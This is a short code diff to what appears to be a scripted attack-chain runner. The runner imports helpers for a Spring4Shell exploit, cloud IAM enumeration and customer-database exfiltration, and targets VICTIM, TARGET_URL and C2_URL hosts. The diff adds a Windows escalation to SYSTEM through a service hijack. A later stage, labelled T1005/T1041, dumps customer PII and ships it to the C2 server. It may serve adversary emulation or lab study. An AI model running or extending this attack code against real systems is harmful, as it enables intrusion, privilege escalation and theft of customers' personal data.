@@ -16,6 +16,7 @@ import {
   exploitSpring4shell,
   exfiltrateCustomerDb,
   enumerateCloudIam,
+  escalateWindowsSystem,
   psqlCmd,
 } from "./tools.js";
 import { VICTIM, TARGET_URL, C2_URL, IS_WINDOWS } from "./config.js";
@@ -112,8 +113,14 @@ export async function runScripted() {
   console.log("   verify:", (await runWebshell(verify)).output);
 
   // 6. Privilege escalation (tomcat->root via sudo on Linux; svc_tomcat->SYSTEM
-  //    via the SiriusBackup service hijack on Windows).
+  //    via the SiriusBackup service hijack on Windows). The Windows proof needs a
+  //    staged .bat + wait + read-grant, so it runs via a tools.js helper after
+  //    the profile's declarative "inspect" step.
   await runStage(profile.privesc);
+  if (IS_WINDOWS) {
+    const who = await escalateWindowsSystem();
+    console.log("   whoami (as SYSTEM):", who.trim() || "(escalation triggered; SYSTEM proof pending)");
+  }
 
   // 7 & 8. Collection + exfiltration (OS-aware in tools.js).
   report("Collection + Exfiltration (T1005, T1041)", "Dumping customer PII and shipping it to C2");
